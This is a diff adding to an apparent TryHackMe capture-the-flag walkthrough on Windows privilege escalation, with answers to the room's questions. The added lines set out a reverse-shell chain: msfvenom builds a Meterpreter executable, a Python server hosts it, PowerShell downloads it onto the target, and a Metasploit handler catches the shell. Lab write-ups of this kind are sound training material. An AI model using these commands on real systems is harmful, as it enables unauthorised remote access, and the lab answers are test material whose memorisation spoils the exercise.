@@ -38,6 +38,20 @@ Download the found exploit and follow the given instructions. After the reverse-
 # Windows Privilege Escalation
 ## If you don't know how to do this, I suggest completing the Metasploit room first!
 
+THM gives us the tip to generate a reverse-shell, upload it and execute it manually. To do so run `msfvenom -p windows/meterpreter/reverse_tcp -a x86 LHOST=YOUR_IP LPORT=YOUR_PORT -f exe -o shell.exe` on your device. In the same directory run `python3 -m http.server PORT` to start a server. On the target device run `powershell -c wget "http://IP:PORT/shell.exe" -outfile "shell.exe". On your device start metasploit by running `mfsconsole`. Enter `use exploit/multi/handler` and `set payload windows/meterpreter/reverse_tcp` set the options to the specifics of your device and start the handler. On the target device start the shell by entering `shell.exe` and a meterpreter-reverse-shell should be established.
+
 **No answer needed**
 
-## 
+## What is the OS version of this windows machine?
+Run 'sysinfo' 
+
+**Windows 2012 R2 (6.3 Build 9600).**
+
+## What is the name of the abnormal service running?
+Get a winPEAS.exe and upload it to the target and run it using the initial shell. Among the running processes one process is marked by winPEAS: "WScheduler.exe" the "W" stands for "Windows"
+
+**WindowsScheduler**
+
+
+
+
